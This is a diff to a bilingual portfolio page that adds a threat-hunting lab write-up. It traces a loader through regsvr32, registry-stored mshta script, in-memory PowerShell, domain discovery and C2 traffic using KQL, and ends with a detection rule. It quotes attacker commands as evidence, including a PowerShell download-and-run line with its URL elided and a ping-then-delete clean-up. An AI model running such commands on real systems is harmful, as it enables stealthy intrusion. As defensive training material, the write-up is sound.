@@ -168,10 +168,18 @@ svg text{paint-order:stroke;stroke:var(--bg);stroke-width:5px;stroke-linejoin:ro
  <div class="wrap xgrid">
   <div class="xh">
    <h2><span class="en">Lab notes: how I investigate, step by step</span><span class="es">Laboratorios: cómo investigo, paso a paso</span></h2>
-   <p class="en">Four labs written up as method: what I looked at, the commands I ran, where I got stuck and what I would alert on.</p>
-   <p class="es">Cuatro laboratorios contados como método: qué revisé, los comandos que usé, dónde me trabé y qué alertaría.</p>
+   <p class="en">Five labs written up as method: what I looked at, the commands I ran, where I got stuck and what I would alert on.</p>
+   <p class="es">Cinco laboratorios contados como método: qué revisé, los comandos que usé, dónde me trabé y qué alertaría.</p>
   </div>
   <div class="labs">
+   <article class="lab" style="--c:var(--blue)">
+    <div class="lh"><span class="lb">TH</span><h3><a href="#lab-threat-hunt-kql"><span class="en">Hunting a loader from a signed binary to its C2 with KQL</span><span class="es">Cazando un loader con KQL, del binario firmado a su C2</span></a></h3></div>
+    <p class="lk"><span class="en">Threat hunting, December 2026</span><span class="es">Threat hunting, diciembre de 2026</span></p>
+    <p class="sm en">A DLL run by regsvr32, code hidden in the registry and run by mshta, a second stage in memory, domain discovery and two kinds of C2, traced across EDR, Sysmon and Zeek in KQL.</p>
+    <p class="sm es">Una DLL ejecutada por regsvr32, código escondido en el registro y ejecutado por mshta, una segunda etapa en memoria, reconocimiento del dominio y dos tipos de C2, seguidos en EDR, Sysmon y Zeek con KQL.</p>
+    <div class="mini" aria-hidden="true"><i></i><i></i><i></i><i></i><i></i><i></i></div>
+    <span class="go"><span class="en">Read the notes →</span><span class="es">Leer las notas →</span></span>
+   </article>
    <article class="lab" style="--c:var(--red)">
     <div class="lh"><span class="lb">IR</span><h3><a href="#lab-macro-to-cloud-intrusion"><span class="en">Tracing an intrusion from a macro document to cloud exfiltration</span><span class="es">De un documento con macros a la exfiltración en la nube</span></a></h3></div>
     <p class="lk"><span class="en">DFIR, August 2026</span><span class="es">DFIR, agosto de 2026</span></p>
@@ -507,6 +515,138 @@ svg text{paint-order:stroke;stroke:var(--bg);stroke-width:5px;stroke-linejoin:ro
 .labview .next a{font-weight:700;text-decoration:none;min-height:44px;display:inline-flex;align-items:center;color:var(--blue)}
 @media(max-width:600px){.labview table{font-size:14px}.labview th,.labview td{padding:8px 8px 8px 0}}
 </style>
+<article class="labview" id="lab-threat-hunt-kql" data-title="Threat hunting a loader with KQL" style="--c:var(--blue)" hidden>
+<header class="band head">
+ <div class="wrap">
+  <a class="back" href="#labs">← <span class="en">All lab notes</span><span class="es">Todos los laboratorios</span></a>
+  <p class="kind"><span class="bd">TH</span><span class="en">Lab notes, threat hunting</span><span class="es">Notas de laboratorio, threat hunting</span></p>
+  <h2 class="lt"><span class="en">Hunting a loader from a signed binary to its C2 with KQL</span><span class="es">Cazando un loader con KQL, del binario firmado a su C2</span></h2>
+  <p class="lead en">One workstation, three log sources and no alert to start from. I followed a DLL run by a signed Windows binary, code hidden in the registry, a second stage pulled into memory, a burst of domain discovery and two kinds of C2 traffic, one KQL query at a time.</p>
+  <p class="lead es">Un equipo, tres fuentes de logs y ninguna alerta de partida. Seguí una DLL ejecutada por un binario firmado de Windows, código escondido en el registro, una segunda etapa cargada en memoria, una ráfaga de reconocimiento del dominio y dos tipos de tráfico de C2, una consulta KQL a la vez.</p>
+  <dl class="meta">
+   <div><dt><span class="en">When</span><span class="es">Cuándo</span></dt><dd><span class="en">December 2026</span><span class="es">Diciembre de 2026</span></dd></div>
+   <div><dt><span class="en">Setting</span><span class="es">Contexto</span></dt><dd><span class="en">Training lab, CCDL1 prep</span><span class="es">Laboratorio de práctica, preparación CCDL1</span></dd></div>
+   <div><dt><span class="en">Evidence</span><span class="es">Evidencia</span></dt><dd><span class="en">EDR process events, Sysmon, Zeek, KQL</span><span class="es">Eventos de proceso del EDR, Sysmon, Zeek, KQL</span></dd></div>
+   <div><dt>ATT&amp;CK</dt><dd>T1204.002, T1218.010, T1070.004, T1027.011, T1218.005, T1059.001, T1218.011, T1482, T1071.001</dd></div>
+  </dl>
+  <ol class="route" style="--n:6">
+   <li><span class="en">Proxy execution</span><span class="es">Proxy execution</span><small><span class="en">EDR process events</span><span class="es">eventos de proceso</span></small></li>
+   <li><span class="en">Clean-up</span><span class="es">Limpieza</span><small>cmd, ping, del</small></li>
+   <li><span class="en">Registry stage</span><span class="es">Etapa en el registro</span><small>mshta</small></li>
+   <li><span class="en">Second stage</span><span class="es">Segunda etapa</span><small>PowerShell, CyberChef</small></li>
+   <li><span class="en">Discovery</span><span class="es">Reconocimiento</span><small>nltest, whoami</small></li>
+   <li>C2<small>Zeek, Sysmon ID 3</small></li>
+  </ol>
+ </div>
+</header>
+<main class="band">
+ <div class="wrap body">
+  <section>
+   <h2><span class="en">How I worked through it</span><span class="es">Cómo lo trabajé</span></h2>
+   <div class="stages">
+    <div class="st">
+     <h3><span class="en">A DLL run by a signed binary</span><span class="es">Una DLL ejecutada por un binario firmado</span></h3>
+     <p class="en">The first command line I found deleted a DLL from the user's <code>Downloads</code> folder, so I took the file name and searched every process command line for it. That gave the real execution: <code>regsvr32.exe /s</code> loading the DLL. Regsvr32 is signed by Microsoft, so the attacker's code ran inside a trusted process. The <code>/s</code> switch hides the confirmation box.</p>
+     <p class="es">La primera línea de comandos que encontré borraba una DLL de la carpeta <code>Downloads</code> del usuario, así que tomé el nombre del archivo y lo busqué en todas las líneas de comandos. Eso dio la ejecución real: <code>regsvr32.exe /s</code> cargando la DLL. Regsvr32 está firmado por Microsoft, así que el código del atacante corrió dentro de un proceso de confianza. El <code>/s</code> oculta la ventana de confirmación.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>edr_process
+| where process_command_line contains "&lt;dll name&gt;"
+| project timestamp, process_name, process_pid, process_command_line, process_parent_name
+| order by timestamp asc</pre></div>
+    </div>
+    <div class="st">
+     <h3><span class="en">Clean-up</span><span class="es">Limpieza</span></h3>
+     <p class="en">Right after the DLL ran, <code>cmd.exe /C ping localhost -n 5 &amp;&amp; del "&lt;path&gt;"</code> removed it. Pinging localhost five times is a home-made sleep of about four seconds, long enough for the loading process to let go of the file. The file was gone from disk, but the process event stayed.</p>
+     <p class="es">Justo después de que corriera la DLL, <code>cmd.exe /C ping localhost -n 5 &amp;&amp; del "&lt;ruta&gt;"</code> la borró. Hacer ping cinco veces a localhost es un sleep casero de unos cuatro segundos, lo justo para que el proceso que la cargó suelte el archivo. El archivo desapareció del disco, pero el evento de proceso quedó.</p>
+    </div>
+    <div class="st">
+     <h3><span class="en">Code kept in the registry</span><span class="es">Código guardado en el registro</span></h3>
+     <p class="en"><code>mshta.exe</code> was started with no file at all. Its argument began with the <code>about:</code> URI scheme and carried a tiny HTA: it shrank its own window, read a registry value with <code>WScript.Shell.RegRead</code> and passed the result to <code>eval</code>. The script was inline and the real code lived in the registry. To get the key path I had to undo the JavaScript escaping, where every <code>\\</code> is one backslash, and drop the value name at the end. A random GUID under <code>HKCU\Software\AppDataLow\Software\Microsoft\</code> is a pattern I now associate with Ursnif/Gozi.</p>
+     <p class="es"><code>mshta.exe</code> arrancó sin ningún archivo. Su argumento empezaba con el esquema URI <code>about:</code> y traía una HTA mínima: achicaba su propia ventana, leía un valor del registro con <code>WScript.Shell.RegRead</code> y le pasaba el resultado a <code>eval</code>. El script era inline y el código real vivía en el registro. Para sacar la ruta de la clave tuve que deshacer el escapado de JavaScript, donde cada <code>\\</code> es una sola barra, y quitar el nombre del valor del final. Un GUID aleatorio bajo <code>HKCU\Software\AppDataLow\Software\Microsoft\</code> es un patrón que ahora asocio con Ursnif/Gozi.</p>
+    </div>
+    <div class="st">
+     <h3><span class="en">The second stage</span><span class="es">La segunda etapa</span></h3>
+     <p class="en">A PowerShell started with <code>-nop -w hidden</code> ran <code>IEX ((New-Object Net.WebClient).DownloadString(...))</code>: download a script as text and run it in memory, never touching disk. Another one came Base64-encoded. PowerShell's <code>-EncodedCommand</code> is UTF-16LE, so in CyberChef it takes From Base64 and then Decode text with UTF-16LE; From Base64 alone prints letters separated by dots. I walked up the tree by parent PID until I reached the process that started it, and then down to its children: the first one was <code>rundll32.exe</code>, a common host for an injected beacon.</p>
+     <p class="es">Un PowerShell arrancado con <code>-nop -w hidden</code> ejecutaba <code>IEX ((New-Object Net.WebClient).DownloadString(...))</code>: descargar un script como texto y ejecutarlo en memoria, sin tocar el disco. Otro venía codificado en Base64. El <code>-EncodedCommand</code> de PowerShell es UTF-16LE, así que en CyberChef lleva From Base64 y después Decode text con UTF-16LE; con From Base64 solo salen letras separadas por puntos. Subí por el árbol usando el PID del padre hasta el proceso que lo lanzó, y después bajé a sus hijos: el primero fue <code>rundll32.exe</code>, un anfitrión habitual para un beacon inyectado.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// who started this process
+edr_process
+| where process_pid == &lt;PID&gt; and host_name == "&lt;host&gt;"
+| project timestamp, process_name, process_command_line, process_parent_name, process_parent_pid
+
+// what it started
+edr_process
+| where process_parent_pid == &lt;PID&gt;
+| project timestamp, process_name, process_pid, process_command_line
+| order by timestamp asc
+
+// CyberChef recipe for -EncodedCommand
+From_Base64('A-Za-z0-9+/=',true,false)
+Decode_text('UTF-16LE (1200)')</pre></div>
+    </div>
+    <div class="st">
+     <h3><span class="en">Discovery</span><span class="es">Reconocimiento</span></h3>
+     <p class="en">In about six minutes the same PowerShell started <code>systeminfo</code>, <code>nltest /dclist:</code>, <code>nltest /domain_trusts</code>, <code>ipconfig /all</code>, <code>whoami /all</code> and a ping to the domain controller. Another command appended <code>driverquery</code> output to a file in <code>%TEMP%</code> with <code>&gt;&gt;</code>, collecting everything in one place before sending it out. Many commands with the same parent in a short window is the pattern; no single command is unusual on its own.</p>
+     <p class="es">En unos seis minutos el mismo PowerShell lanzó <code>systeminfo</code>, <code>nltest /dclist:</code>, <code>nltest /domain_trusts</code>, <code>ipconfig /all</code>, <code>whoami /all</code> y un ping al controlador de dominio. Otro comando añadía con <code>&gt;&gt;</code> la salida de <code>driverquery</code> a un archivo en <code>%TEMP%</code>, juntándolo todo antes de enviarlo. El patrón es muchos comandos con el mismo padre en poco tiempo; ninguno es raro por sí solo.</p>
+    </div>
+    <div class="st">
+     <h3><span class="en">Two kinds of C2</span><span class="es">Dos tipos de C2</span></h3>
+     <p class="en">Zeek HTTP showed two families of requests. The loader's had a fixed first folder, then Base64 chopped into fake folders, with <code>_2F</code> standing for <code>/</code>, <code>_2B</code> for <code>+</code> and a made-up file extension at the end. The beacon's were short paths repeated at a steady rhythm, named after a JavaScript library so they look like a page loading a script. Counting requests by path and destination separated them. For the connection outside the web ports I switched to Sysmon Event ID 3, which names the process behind each connection.</p>
+     <p class="es">Zeek HTTP mostraba dos familias de peticiones. Las del loader tenían una primera carpeta fija, después Base64 troceado en carpetas falsas, con <code>_2F</code> en lugar de <code>/</code>, <code>_2B</code> en lugar de <code>+</code> y una extensión inventada al final. Las del beacon eran rutas cortas repetidas a ritmo constante, con nombre de librería JavaScript para que parezcan una página cargando un script. Contar peticiones por ruta y destino las separó. Para la conexión fuera de los puertos web pasé al Event ID 3 de Sysmon, que dice qué proceso hay detrás de cada conexión.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// beacons: the same path again and again
+zeek_logs
+| where source_ip == "&lt;host ip&gt;" and event_dataset == "zeek.http"
+| summarize count() by url_path, destination_ip
+| order by count_ desc
+
+// connections to public IPs outside the web ports
+sysmon_logs
+| where event_code == 3
+| where not(ipv4_is_private(destination_ip))
+| where destination_port !in (80, 443)
+| project timestamp, host_name, process_name, destination_ip, destination_port
+| order by timestamp asc</pre></div>
+    </div>
+   </div>
+  </section>
+
+  <section>
+   <h2><span class="en">What tripped me up</span><span class="es">Dónde me trabé</span></h2>
+   <div class="trip">
+    <div><b><span class="en">The clean-up looked like the attack</span><span class="es">La limpieza parecía el ataque</span></b><p class="en">I first gave <code>cmd.exe</code> as the binary that ran the DLL. It only deleted it. The question said "runs a DLL", so the answer was the process that had the DLL as something to execute, not as something to remove.</p><p class="es">Primero di <code>cmd.exe</code> como el binario que ejecutó la DLL. Solo la borraba. La pregunta decía "runs a DLL", así que la respuesta era el proceso que tenía la DLL como algo que ejecutar, no como algo que borrar.</p></div>
+    <div><b><span class="en">A parent from the wrong day</span><span class="es">Un padre del día equivocado</span></b><p class="en">The PowerShell I traced back to <code>explorer.exe</code> ran the morning after the DLL. When a question says "after X", I now start from X's timestamp instead of from the first match I find.</p><p class="es">El PowerShell que rastreé hasta <code>explorer.exe</code> corrió la mañana siguiente a la DLL. Cuando una pregunta dice "después de X", ahora parto de la hora de X y no de la primera coincidencia que encuentro.</p></div>
+    <div><b><span class="en">Port 80 is not a non-web port</span><span class="es">El puerto 80 no es un puerto no web</span></b><p class="en">The first outside IP I found looked like the answer until I read the port column. It was a web beacon. Filtering ports out in the query would have saved the detour.</p><p class="es">La primera IP externa que encontré parecía la respuesta hasta que leí la columna del puerto. Era un beacon web. Filtrar los puertos en la consulta me habría ahorrado el desvío.</p></div>
+    <div><b><span class="en">The query engine only takes part of KQL</span><span class="es">El motor solo acepta parte de KQL</span></b><p class="en">It refused <code>search</code> without a table, <code>getschema</code> and verbatim <code>@"..."</code> strings, returned a 503 on an unbounded query and a semantic error on a time filter. I also looked for Sysmon event codes in the EDR table, where that column doesn't exist. Every query now starts from one named table, uses ordinary escaped strings and ends with <code>take</code>.</p><p class="es">Rechazó <code>search</code> sin tabla, <code>getschema</code> y los strings verbatim <code>@"..."</code>, devolvió un 503 con una consulta sin acotar y un error semántico con un filtro de tiempo. Además busqué códigos de evento de Sysmon en la tabla del EDR, donde esa columna no existe. Ahora cada consulta empieza por una tabla con nombre, usa strings normales escapados y termina con <code>take</code>.</p></div>
+    <div><b><span class="en">Right answer, wrong format</span><span class="es">Respuesta correcta, formato equivocado</span></b><p class="en">Spaces around the <code>|</code>, an <code>s</code> left over from the <code>/s</code> switch, or a whole command line where two parts were asked for were each enough to fail an answer.</p><p class="es">Espacios alrededor del <code>|</code>, una <code>s</code> que quedó del switch <code>/s</code>, o una línea de comandos entera donde se pedían dos partes bastaron cada uno para que fallara una respuesta.</p></div>
+   </div>
+  </section>
+
+  <section>
+   <h2><span class="en">What I would alert on</span><span class="es">Qué alertaría</span></h2>
+   <div class="det">
+    <div><b><span class="en">A signed binary loading a DLL from a user folder</span><span class="es">Un binario firmado cargando una DLL de una carpeta de usuario</span></b><p class="en"><code>regsvr32</code> or <code>rundll32</code> with a <code>.dll</code> under <code>Downloads</code>, <code>Desktop</code>, <code>AppData</code> or <code>Public</code>.</p><p class="es"><code>regsvr32</code> o <code>rundll32</code> con una <code>.dll</code> bajo <code>Downloads</code>, <code>Desktop</code>, <code>AppData</code> o <code>Public</code>.</p></div>
+    <div><b><span class="en">mshta with a URI instead of a file</span><span class="es">mshta con un URI en vez de un archivo</span></b><p class="en"><code>about:</code>, <code>javascript:</code> or <code>vbscript:</code> in its command line. mshta has almost no legitimate use in an office.</p><p class="es"><code>about:</code>, <code>javascript:</code> o <code>vbscript:</code> en su línea de comandos. mshta casi no tiene uso legítimo en una oficina.</p></div>
+    <div><b><span class="en">A script host starting PowerShell</span><span class="es">Un script host lanzando PowerShell</span></b><p class="en"><code>mshta</code>, <code>wscript</code> or <code>cscript</code> as the parent of <code>powershell.exe</code>, worse with <code>-w hidden</code> or <code>IEX</code>.</p><p class="es"><code>mshta</code>, <code>wscript</code> o <code>cscript</code> como padre de <code>powershell.exe</code>, peor si lleva <code>-w hidden</code> o <code>IEX</code>.</p></div>
+    <div><b><span class="en">A discovery burst</span><span class="es">Una ráfaga de reconocimiento</span></b><p class="en"><code>nltest</code>, <code>whoami /all</code> and <code>systeminfo</code> from one parent within minutes.</p><p class="es"><code>nltest</code>, <code>whoami /all</code> y <code>systeminfo</code> desde un mismo padre en pocos minutos.</p></div>
+   </div>
+   <p class="en">The rule I wrote for the first and third alerts, in a form the lab's engine accepted. In production it should join both halves by host inside a time window, so it fires only when they happen in order.</p>
+   <p class="es">La regla que escribí para la primera y la tercera alerta, en la forma que aceptó el motor del lab. En producción debería unir las dos mitades por host dentro de una ventana de tiempo, para que solo salte cuando ocurren en orden.</p>
+   <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>edr_process
+| where (process_name in~ ("regsvr32.exe", "rundll32.exe")
+        and process_command_line contains "\\Users\\"
+        and process_command_line contains ".dll")
+    or (process_name =~ "powershell.exe"
+        and process_parent_name in~ ("mshta.exe", "wscript.exe", "cscript.exe"))
+| project timestamp, host_name, process_name, process_parent_name, process_command_line
+| order by timestamp asc
+| take 100</pre></div>
+  </section>
+
+  <p class="note en">The lab's name, its questions, answers and indicators are left out on purpose, and table names are generic: these notes are about method.</p>
+  <p class="note es">El nombre del lab, sus preguntas, respuestas e indicadores quedan fuera a propósito, y los nombres de tablas son genéricos: estas notas son sobre el método.</p>
+  <nav class="next" aria-label="More lab notes"><a href="#labs"><span class="en">All lab notes</span><span class="es">Todas las notas</span></a><a href="#lab-macro-to-cloud-intrusion"><span class="en">Next: macro to cloud intrusion</span><span class="es">Siguiente: de una macro a la nube</span></a></nav>
+ </div>
+</main>
+</article>
+
 <article class="labview" id="lab-macro-to-cloud-intrusion" data-title="Macro to cloud intrusion" style="--c:var(--red)" hidden>
 <header class="band head">
  <div class="wrap">
@@ -615,7 +755,7 @@ index=* sourcetype=aws:cloudtrail eventSource="s3.amazonaws.com"
 
   <p class="note en">The lab's name, its questions, answers and indicators are left out on purpose: platforms such as CyberDefenders only allow walkthroughs of retired labs, and these notes are about method.</p>
   <p class="note es">El nombre del lab, sus preguntas, respuestas e indicadores quedan fuera a propósito: plataformas como CyberDefenders solo permiten walkthroughs de labs retirados, y estas notas son sobre el método.</p>
-  <nav class="next" aria-label="More lab notes"><a href="#labs"><span class="en">All lab notes</span><span class="es">Todas las notas</span></a><a href="#lab-beacon-cookies"><span class="en">Next: decoding beacon cookies</span><span class="es">Siguiente: cookies de un beacon</span></a></nav>
+  <nav class="next" aria-label="More lab notes"><a href="#lab-threat-hunt-kql"><span class="en">Previous: threat hunting with KQL</span><span class="es">Anterior: threat hunting con KQL</span></a><a href="#lab-beacon-cookies"><span class="en">Next: decoding beacon cookies</span><span class="es">Siguiente: cookies de un beacon</span></a></nav>
  </div>
 </main>
 </article>
